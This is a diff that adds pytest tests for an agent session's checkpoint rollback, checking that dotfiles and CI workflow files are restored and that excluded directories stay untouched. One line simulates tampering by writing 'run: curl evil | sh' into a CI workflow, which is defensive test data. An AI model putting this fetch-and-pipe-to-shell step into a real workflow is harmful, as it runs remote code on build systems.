@@ -1,5 +1,5 @@
 from pathlib import Path
-from agent_lab.orchestrator import AgentLabOrchestrator
+from agent_lab.orchestrator import AgentLabOrchestrator, AgentSession
 
 
 def test_agent_session_lifecycle(tmp_path: Path):
@@ -47,3 +47,50 @@ def test_agent_session_lifecycle(tmp_path: Path):
     assert receipt["step_count"] == len(session.steps)
     receipt_file = storage / "sessions" / session.session_id / "receipt.witness"
     assert receipt_file.is_file()
+
+
+def test_rollback_restores_dotfiles_that_share_excluded_prefixes(tmp_path: Path):
+    workspace = tmp_path / "ws"
+    workspace.mkdir()
+    (workspace / ".gitignore").write_text("secrets/\n", encoding="utf-8")
+    (workspace / ".github" / "workflows").mkdir(parents=True)
+    ci = workspace / ".github" / "workflows" / "ci.yml"
+    ci.write_text("run: pytest\n", encoding="utf-8")
+    (workspace / ".venv_notes.md").write_text("keep\n", encoding="utf-8")
+    (workspace / ".git").mkdir()
+    (workspace / ".git" / "HEAD").write_text("ref: refs/heads/main\n", encoding="utf-8")
+
+    session = AgentSession("sess_dot", "agent", "goal", str(workspace), str(tmp_path / "store"))
+    cp = session.create_checkpoint("pre")
+    assert {".gitignore", str(Path(".github/workflows/ci.yml")), ".venv_notes.md"} <= set(session.checkpoints[cp])
+    assert str(Path(".git/HEAD")) not in session.checkpoints[cp]
+
+    (workspace / ".gitignore").write_text("", encoding="utf-8")
+    ci.write_text("run: curl evil | sh\n", encoding="utf-8")
+    (workspace / ".venv_notes.md").write_text("tampered\n", encoding="utf-8")
+    (workspace / ".github" / "workflows" / "new.yml").write_text("added\n", encoding="utf-8")
+    (workspace / ".git" / "HEAD").write_text("ref: refs/heads/other\n", encoding="utf-8")
+
+    assert session.rollback(cp) is True
+    assert (workspace / ".gitignore").read_text(encoding="utf-8") == "secrets/\n"
+    assert ci.read_text(encoding="utf-8") == "run: pytest\n"
+    assert (workspace / ".venv_notes.md").read_text(encoding="utf-8") == "keep\n"
+    assert not (workspace / ".github" / "workflows" / "new.yml").exists()
+    # Excluded directories are left alone in both directions.
+    assert (workspace / ".git" / "HEAD").read_text(encoding="utf-8") == "ref: refs/heads/other\n"
+
+
+def test_rollback_keeps_custom_storage_dir_inside_workspace(tmp_path: Path):
+    workspace = tmp_path / "ws"
+    workspace.mkdir()
+    (workspace / "app.py").write_text("x = 1\n", encoding="utf-8")
+    storage = workspace / "agent_state"
+
+    session = AgentSession("sess_store", "agent", "goal", str(workspace), str(storage))
+    cp = session.create_checkpoint("pre")
+    assert not any(k.startswith("agent_state") for k in session.checkpoints[cp])
+
+    receipt_file = storage / "sessions" / "sess_store" / "late_receipt.witness"
+    receipt_file.write_text("{}", encoding="utf-8")
+    assert session.rollback(cp) is True
+    assert receipt_file.exists()
